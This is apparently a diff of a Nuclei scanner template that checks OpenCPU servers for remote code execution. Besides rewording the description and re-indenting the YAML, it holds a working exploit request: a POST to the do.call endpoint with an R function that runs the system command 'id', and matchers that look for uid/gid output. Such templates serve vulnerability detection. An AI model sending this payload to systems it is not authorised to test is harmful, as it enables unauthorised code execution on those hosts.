@@ -4,43 +4,43 @@ info:
   name: OpenCPU - Remote Code Execution
   author: wa1tf0rme
   severity: critical
-  description: |
-    Check for remote code execution via OpenCPU was conducted.
+  description: |-
+    This system is vulnerable to Remote Code Execution (RCE) through OpenCPU, allowing unauthorized code to run. This critical flaw could lead to full system compromise and data theft. The IT team should immediately investigate and apply necessary security updates for OpenCPU.
   reference:
-    - https://pulsesecurity.co.nz/articles/R-Shells
-    - https://github.com/opencpu/opencpu/
+  - https://pulsesecurity.co.nz/articles/R-Shells
+  - https://github.com/opencpu/opencpu/
   metadata:
     max-request: 1
   tags: rce,opencpu,oss,vuln
 
 http:
-  - method: POST
-    path:
-      - "{{BaseURL}}/ocpu/library/base/R/do.call/json"
+- method: POST
+  path:
+  - "{{BaseURL}}/ocpu/library/base/R/do.call/json"
 
-    body: |
-      what=function(x){  return(system(paste('id'), intern %3d T))}&args={}
+  body: |
+    what=function(x){  return(system(paste('id'), intern %3d T))}&args={}
 
-    headers:
-      Content-Type: application/x-www-form-urlencoded
-    max-redirects: 2
-    redirects: true
+  headers:
+    Content-Type: application/x-www-form-urlencoded
+  max-redirects: 2
+  redirects: true
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        words:
-          - uid=
-          - gid=
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - uid=
+    - gid=
+    condition: and
 
-      - type: status
-        status:
-          - 201
+  - type: status
+    status:
+    - 201
 
-    extractors:
-      - type: regex
-        group: 1
-        regex:
-          - \(([a-z-]+)\)
+  extractors:
+  - type: regex
+    group: 1
+    regex:
+    - \(([a-z-]+)\)
 # digest: 4b0a00483046022100a84f09efb219325c2f11c3ce7db59b82edc4ee84c56c5399b67b504d5c8f919f022100b3b456384ff17e69db07f12c5826dc5e8880ee07f8666597bd3c0b884b6e0c04:922c64590222798bb761d5b6d8e72950
